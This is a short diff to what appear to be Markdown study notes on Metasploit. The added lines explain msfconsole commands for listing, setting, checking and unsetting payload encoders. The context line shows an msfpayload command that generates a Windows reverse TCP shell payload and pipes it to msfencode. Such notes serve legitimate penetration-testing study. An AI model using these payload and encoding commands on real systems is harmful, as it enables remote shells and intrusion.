@@ -21,4 +21,7 @@ msfpayload windows/shell_reverse_tcp LHOST=127.0.0.1 LPORT=4444 R | msfencode -b
 
 ##### `show encoders`
 - This command in the `msfconsole` shows encoders avaliable 
-- use the 
+- use `set Encoder <name of encoder>` to select it
+- `show advanced` verifies it
+- `unset Encoder` unsets it
+
